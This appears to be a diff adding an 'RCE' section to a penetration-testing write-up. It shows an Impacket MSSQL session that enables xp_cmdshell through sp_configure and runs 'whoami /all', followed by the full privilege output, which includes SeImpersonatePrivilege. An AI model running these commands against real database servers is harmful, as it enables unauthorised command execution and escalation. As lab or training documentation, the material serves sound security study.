@@ -645,3 +645,113 @@ Impacket v0.9.24.dev1+20211013.152215.3fe2d73a - Copyright 2021 SecureAuth Corpo
 SQL> 
 
 ```
+
+RCE:
+
+```
+SQL> EXECUTE sp_configure 'show advanced options', 1;
+[*] INFO(SQL01\SQLEXPRESS): Line 185: Configuration option 'show advanced options' changed from 0 to 1. Run the RECONFIGURE statement to install.
+SQL> RECONFIGURE;
+SQL> EXECUTE sp_configure 'xp_cmdshell', 1;
+[*] INFO(SQL01\SQLEXPRESS): Line 185: Configuration option 'xp_cmdshell' changed from 1 to 1. Run the RECONFIGURE statement to install.
+SQL> RECONFIGURE;
+SQL> exec xp_cmdshell 'whoami /all'
+output                                                                                                                                                                                                                                                            
+
+---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------   
+
+NULL                                                                                                                                                                                                                                                              
+
+USER INFORMATION                                                                                                                                                                                                                                                  
+
+----------------                                                                                                                                                                                                                                                  
+
+NULL                                                                                                                                                                                                                                                              
+
+User Name                   SID                                                                                                                                                                                                                                   
+
+=========================== ===============================================================                                                                                                                                                                       
+
+nt service\mssql$sqlexpress S-1-5-80-3880006512-4290199581-1648723128-3569869737-3631323133                                                                                                                                                                       
+
+NULL                                                                                                                                                                                                                                                              
+
+NULL                                                                                                                                                                                                                                                              
+
+GROUP INFORMATION                                                                                                                                                                                                                                                 
+
+-----------------                                                                                                                                                                                                                                                 
+
+NULL                                                                                                                                                                                                                                                              
+
+Group Name                           Type             SID          Attributes                                                                                                                                                                                     
+
+==================================== ================ ============ ==================================================                                                                                                                                             
+
+Mandatory Label\High Mandatory Level Label            S-1-16-12288                                                                                                                                                                                                
+
+Everyone                             Well-known group S-1-1-0      Mandatory group, Enabled by default, Enabled group                                                                                                                                             
+
+BUILTIN\Performance Monitor Users    Alias            S-1-5-32-558 Mandatory group, Enabled by default, Enabled group                                                                                                                                             
+
+BUILTIN\Users                        Alias            S-1-5-32-545 Mandatory group, Enabled by default, Enabled group                                                                                                                                             
+
+NT AUTHORITY\SERVICE                 Well-known group S-1-5-6      Mandatory group, Enabled by default, Enabled group                                                                                                                                             
+
+CONSOLE LOGON                        Well-known group S-1-2-1      Mandatory group, Enabled by default, Enabled group                                                                                                                                             
+
+NT AUTHORITY\Authenticated Users     Well-known group S-1-5-11     Mandatory group, Enabled by default, Enabled group                                                                                                                                             
+
+NT AUTHORITY\This Organization       Well-known group S-1-5-15     Mandatory group, Enabled by default, Enabled group                                                                                                                                             
+
+LOCAL                                Well-known group S-1-2-0      Mandatory group, Enabled by default, Enabled group                                                                                                                                             
+
+NT SERVICE\ALL SERVICES              Well-known group S-1-5-80-0   Mandatory group, Enabled by default, Enabled group                                                                                                                                             
+
+NULL                                                                                                                                                                                                                                                              
+
+NULL                                                                                                                                                                                                                                                              
+
+PRIVILEGES INFORMATION                                                                                                                                                                                                                                            
+
+----------------------                                                                                                                                                                                                                                            
+
+NULL                                                                                                                                                                                                                                                              
+
+Privilege Name                Description                               State                                                                                                                                                                                     
+
+============================= ========================================= ========                                                                                                                                                                                  
+
+SeAssignPrimaryTokenPrivilege Replace a process level token             Disabled                                                                                                                                                                                  
+
+SeIncreaseQuotaPrivilege      Adjust memory quotas for a process        Disabled                                                                                                                                                                                  
+
+SeChangeNotifyPrivilege       Bypass traverse checking                  Enabled                                                                                                                                                                                   
+
+SeImpersonatePrivilege        Impersonate a client after authentication Enabled                                                                                                                                                                                   
+
+SeCreateGlobalPrivilege       Create global objects                     Enabled                                                                                                                                                                                   
+
+SeIncreaseWorkingSetPrivilege Increase a process working set            Disabled                                                                                                                                                                                  
+
+NULL                                                                                                                                                                                                                                                              
+
+NULL                                                                                                                                                                                                                                                              
+
+USER CLAIMS INFORMATION                                                                                                                                                                                                                                           
+
+-----------------------                                                                                                                                                                                                                                           
+
+NULL                                                                                                                                                                                                                                                              
+
+User claims unknown.                                                                                                                                                                                                                                              
+
+NULL                                                                                                                                                                                                                                                              
+
+Kerberos support for Dynamic Access Control on this device has been disabled.                                                                                                                                                                                     
+
+NULL                                                                                                                                                                                                                                                              
+
+SQL> 
+
+```
